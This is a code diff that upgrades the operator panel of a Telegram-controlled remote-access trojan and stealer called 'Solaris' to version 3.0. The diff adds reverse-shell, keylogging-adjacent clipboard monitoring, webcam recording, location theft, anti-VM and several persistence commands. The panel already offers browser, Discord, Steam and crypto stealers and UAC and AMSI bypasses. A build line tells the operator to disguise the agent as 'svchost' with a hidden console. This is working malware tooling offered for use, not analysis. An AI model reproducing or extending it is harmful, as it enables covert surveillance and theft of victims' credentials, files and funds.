@@ -1,4 +1,4 @@
-# panel.py — Solaris Control Panel v2.5
+# panel.py — Solaris Control Panel v3.0
 import asyncio, json, logging, os, re, secrets, string, sys, time, uuid, base64, random, zipfile, io
 from datetime import datetime
 from logging.handlers import RotatingFileHandler
@@ -108,22 +108,28 @@ async def _m(a=False):
     return kb.as_markup()
 
 async def _ac(k):
-    """Agent control card — beautiful grouped layout"""
+    """Agent control card — full v3 layout"""
     kb = InlineKeyboardBuilder()
 
     # Media
     kb.button(text="📸 Скрин", callback_data=f"cmd:screenshot:{k}")
+    kb.button(text="🔤 OCR", callback_data=f"cmd:scr_ocr:{k}")
     kb.button(text="🎥 Запись", callback_data=f"cmd:screenrec:{k}")
     kb.button(text="📷 Вебка", callback_data=f"cmd:webcam:{k}")
+    kb.button(text="🎬 CamRec", callback_data=f"cmd:camrec:{k}")
     kb.button(text="🎤 Мик", callback_data=f"cmd:mic:{k}")
 
     # System
     kb.button(text="💻 Шелл", callback_data=f"cmd:shell:{k}")
     kb.button(text="📂 Файлы", callback_data=f"cmd:files:{k}")
+    kb.button(text="⬇️ Download", callback_data=f"cmd:download:{k}")
+    kb.button(text="⬆️ Upload", callback_data=f"cmd:upload:{k}")
     kb.button(text="🪟 Процессы", callback_data=f"cmd:processes:{k}")
+    kb.button(text="💀 Kill", callback_data=f"cmd:prockill:{k}")
     kb.button(text="📝 Буфер", callback_data=f"cmd:clipboard:{k}")
+    kb.button(text="👁 ClipMon", callback_data=f"cmd:clipmon:{k}")
 
-    # Stealer section
+    # Stealer
     kb.button(text="💎 Full Steal", callback_data=f"cmd:full_steal:{k}")
     kb.button(text="🔑 Браузеры", callback_data=f"cmd:browsers:{k}")
     kb.button(text="🎧 Дискорд", callback_data=f"cmd:discord_stealer:{k}")
@@ -131,23 +137,29 @@ async def _ac(k):
     kb.button(text="🎮 Стим", callback_data=f"cmd:steam_stealer:{k}")
     kb.button(text="💰 Крипта", callback_data=f"cmd:crypto_stealer:{k}")
     kb.button(text="📱 Android", callback_data=f"cmd:android_steal:{k}")
+    kb.button(text="📍 Loc", callback_data=f"cmd:android_loc:{k}")
     kb.button(text="📶 Wi-Fi", callback_data=f"cmd:wifi:{k}")
+    kb.button(text="🕵️ AntiVM", callback_data=f"cmd:antivm:{k}")
 
-    # Control
+    # Persist & control
     kb.button(text="⌨️ Кейлог", callback_data=f"cmd:keylogger:{k}")
     kb.button(text="🌐 Гео", callback_data=f"cmd:ipgeo:{k}")
     kb.button(text="🔒 Блок", callback_data=f"cmd:lock:{k}")
     kb.button(text="🔌 Питание", callback_data=f"cmd:power:{k}")
     kb.button(text="💬 MsgBox", callback_data=f"cmd:msgbox:{k}")
     kb.button(text="📁 Автостарт", callback_data=f"cmd:autostart:{k}")
+    kb.button(text="⏰ SchTask", callback_data=f"cmd:schtask:{k}")
+    kb.button(text="📂 Startup", callback_data=f"cmd:startup:{k}")
+    kb.button(text="📋 RegDump", callback_data=f"cmd:regdump:{k}")
     kb.button(text="🛡 UAC", callback_data=f"cmd:uac:{k}")
     kb.button(text="🧠 AMSI", callback_data=f"cmd:amsi:{k}")
     kb.button(text="🔗 WMI", callback_data=f"cmd:persist_wmi:{k}")
+    kb.button(text="💀 RevShell", callback_data=f"cmd:revshell:{k}")
     kb.button(text="❌ Выход", callback_data=f"cmd:quit:{k}")
     kb.button(text="🗑 Удалить", callback_data=f"cmd:uninstall:{k}")
 
     kb.button(text="⬅️ Назад к списку", callback_data="menu:agents")
-    kb.adjust(2, 2, 2, 2, 2, 2, 2, 2, 2, 2, 2, 2, 1)
+    kb.adjust(2, 2, 2, 2, 2, 2, 2, 2, 2, 2, 2, 2, 2, 2, 2, 2, 1)
     return kb.as_markup()
 
 # ─── START + CAPTCHA ───────────────────────────────────────────────────────
@@ -293,7 +305,7 @@ async def _send_welcome(msg: Message, is_callback=False):
         f"Добро пожаловать.\n"
         f"Статус: <b>{role}</b>\n\n"
         "Owner: @Adpuan\n"
-        "Версия панели: <code>2.5</code>\n\n"
+        "Версия панели: <code>3.0</code>\n\n"
         "Выбери действие:"
     )
 
@@ -364,7 +376,7 @@ async def _gen_agent(c: CallbackQuery):
     async with aiosqlite.connect(DB) as db:
         await db.execute(
             "INSERT INTO agents(agent_key, hostname, os, ip, last_seen, created_at, operator_id, version) VALUES(?, ?, ?, ?, ?, ?, ?, ?)",
-            (agent_key, "pending", "pending", "pending", 0, time.time(), c.from_user.id, "2.5.0")
+            (agent_key, "pending", "pending", "pending", 0, time.time(), c.from_user.id, "3.0.0")
         )
         await db.commit()
 
@@ -376,7 +388,7 @@ async def _gen_agent(c: CallbackQuery):
             caption=(
                 f"✅ <b>Агент готов</b> ({fmt.upper()})\n\n"
                 f"🔑 Ключ: <code>{agent_key}</code>\n"
-                f"📦 Версия: <code>2.5.0</code>\n\n"
+                f"📦 Версия: <code>3.0.0</code>\n\n"
                 f"<b>Сборка EXE (Windows):</b>\n"
                 f"<code>pyinstaller --onefile --noconsole --name svchost {file_path.name}</code>"
             )
@@ -437,7 +449,7 @@ async def _info(c: CallbackQuery):
         "║        <b>SOLARIS</b>        ║\n"
         "╚══════════════════════════╝\n\n"
         "Панель управления агентами\n"
-        "Версия: <code>2.5.0</code>\n"
+        "Версия: <code>3.0.0</code>\n"
         "Owner: @Adpuan\n\n"
         "Стиллер • Управление • Утилиты"
     )
